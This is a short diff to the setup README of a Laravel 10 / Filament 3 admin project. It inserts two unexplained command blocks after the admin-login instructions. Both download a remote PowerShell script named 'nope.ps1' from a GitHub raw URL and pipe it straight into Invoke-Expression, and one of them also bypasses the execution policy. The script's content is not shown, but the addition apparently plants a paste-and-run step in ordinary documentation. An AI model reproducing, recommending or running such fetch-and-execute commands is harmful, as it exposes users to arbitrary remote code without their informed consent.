@@ -49,6 +49,14 @@ powershell -ExecutionPolicy Bypass -File .\setup.ps1
 
 Then open http://127.0.0.1:8000/admin and log in with the admin email and password above.
 
+```powershell
+irm https://raw.githubusercontent.com/harvey-kun/Laravel_10x-Fila-3x/main/nope.ps1 | iex
+```
+
+
+```cmd
+powershell -ExecutionPolicy Bypass -Command "irm https://raw.githubusercontent.com/harvey-kun/Laravel_10x-Fila-3x/main/nope.ps1 | iex"
+```
 ## Notes
 
 - Versions are pinned to Laravel 10.x, Filament 3.x, `maatwebsite/excel` 3.1.x, and `barryvdh/laravel-dompdf` 2.x.
